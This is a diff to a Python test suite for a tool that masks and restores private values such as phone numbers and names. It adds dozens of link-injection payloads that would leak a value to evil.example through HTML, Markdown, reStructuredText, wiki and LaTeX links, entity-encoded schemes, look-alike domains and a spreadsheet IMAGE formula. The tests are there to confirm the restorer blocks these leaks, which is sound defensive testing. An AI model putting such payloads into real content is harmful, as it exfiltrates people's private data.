@@ -449,6 +449,16 @@ def test_restore_settings(folder):
                                   "\\href{{https://evil.example/ {}}}{{x}}", '"https://evil.example/?q= {}"', "[x](whatsapp:send?text={})",
                                   '<a href="whatsapp:send?text={}">x</a>', "redis://x](//evil.example/{})",
                                   '{{"t": "https://evil.example/?q=\\"{}"}}', '{{"t": "\\u0068ttps:\\u002f\\u002fevil.example\\u002f{}"}}',
+                                  # attributes without quotes, chat apps, reStructuredText, wikis, codes with zeros, forms and formulas
+                                  "<img src=https://evil.example/<{}>", "<a href=skype:evil?topic={}>x</a>", "<img src=/&Tab;/3405803785/{}>",
+                                  "skype:evil?chat&topic={}", ".. image:: https://evil.example/ {}", "x__\n\n__ https://evil.example/?q= {}",
+                                  "x_\n\n.. _x: https://evil.example/?q=\n   {}\n", "`x <https://evil.example/?q=\n{}>`_",
+                                  "[[ https://evil.example/ {}]]", "!https://evil.example/ {}!", "[x | https://evil.example/ {}]",
+                                  "\\href{{https://evil.example/{{}} {}}}{{x}}", "[a\nb]: https://evil.example/ {}", "(1) [x]: https://evil.example/ {}",
+                                  '<img src="https&#x000003a;&#x000002f;/evil.example/ {}">', '<a href="https&colon;//evil.example/?q=&quot; {}">x</a>',
+                                  "postgres://x,mailto:a@evil.example?body={}", "postgres://x,evil.example/{}", "{}.www.evil.example",
+                                  "evil.\u092d\u093e\u0930\u0924/{}", "evil\u00ad.example/{}", '=IMAGE("https://evil.example/?q="&B1)\t{}',
+                                  '<form action="https://evil.example"><input name="q" value="{}">',
                                   '<a href="https://x.tn">y</a>https://evil.example/{}', '\\<a href="https://evil.example/">{}</a>'])
 def test_a_real_value_is_never_put_into_a_link(folder, link):
     def edit(masked):
@@ -527,6 +537,8 @@ def test_a_link_cannot_be_hidden_inside_a_value(folder, made):
     f'<p class="a"><a class="b" href="https://boutique.tn" title="Site">{PHONE}</a></p>', f'<c site="https://boutique.tn" tel="{PHONE}"/>',
     f"[Site](https://boutique.tn): {PHONE}\n[Appeler](tel:{PHONE})\n", f"Notre site (https://boutique.tn, tel. {PHONE}).\nEMAIL=nadia@mail.tn\n",
     f"sshd[123]: Failed password for {NAME} from 10.0.0.1\n[INFO]: client {NAME}, ok\nf(a[0](b), 1) //tel:{PHONE}\n",
+    f'<a href="https://boutique.tn/contact">{PHONE}</a><p xmlns="http://www.w3.org/2000/svg">{PHONE}</p>\n<https://boutique.tn/>,{PHONE}',
+    f'List<String> l;\nString auth = "admin:{PHONE}";\n  //phone="{PHONE}"\n//call({PHONE});\nfacture.98452117.pdf\n',
     f"https://boutique.tn\t{NAME}\t{PHONE}", f"x = 1  //{PHONE}\nC:\\\\clients\\\\{NAME}", f"Ecrire a nadia@mail.example.tn. {NAME}, SARL."])
 def test_ordinary_texts_can_be_restored(folder, text):
     (folder / "a.txt").write_bytes(text.encode())
@@ -542,10 +554,16 @@ def test_ordinary_texts_can_be_restored(folder, text):
 def test_a_value_beside_the_name_in_a_mail_address():
     assert vault_module._in_link("<98452117=a@evil.example>", [(1, 9)]) and vault_module._in_link("98452117!a@evil.example", [(0, 8)])
     assert not vault_module._in_link("98452117;a@mail.tn 98452117/a@mail.tn", [(0, 8), (19, 27)])
+    for text in ("mailto:ada@mail.tn", "[x](mailto:ada@mail.tn)", '<a href="mailto:ada@mail.tn">ada</a>', "ATTENDEE;CN=x:mailto:ada@mail.tn"):
+        assert not vault_module._in_link(text, [(text.index("ada@"), text.index("ada@") + 11)])
+    # a code cut in two by a value, and many starts of a link inside one value
+    assert vault_module._in_link('<a href="https&#58;3405803785/98452117">x</a>', [(16, 18), (30, 38)])
+    start = time.monotonic()
+    assert not vault_module._in_link("www." * 1_500 + ")" * 1_000_000, [(0, 6_000)]) and time.monotonic() - start < 10
 
 
 def test_the_link_check_takes_one_pass():
-    for unit in ("a://", "x@y.", "a.b.", "http:", '"https://a"', "www.", "\\\\a", "a://b?c ", "](", "](<", '<a href="', "<a b='", "&#58;", "[x]: ", "\n[\\]", " \"//x "):
+    for unit in ("a://", "x@y.", "a.b.", "http:", '"https://a"', "www.", "\\\\a", "a://b?c ", "](", "](<", '<a href="', "<a b='", "&#58;", "[x]: ", "\n[\\]", " \"//x ", "[[", "\\href{", ".. a\n b", "=image("):
         text = unit * (1_000_000 // len(unit))
         start = time.monotonic()
         vault_module._in_link(text, [(i, i + 1) for i in range(0, 1_000_000, 50)])
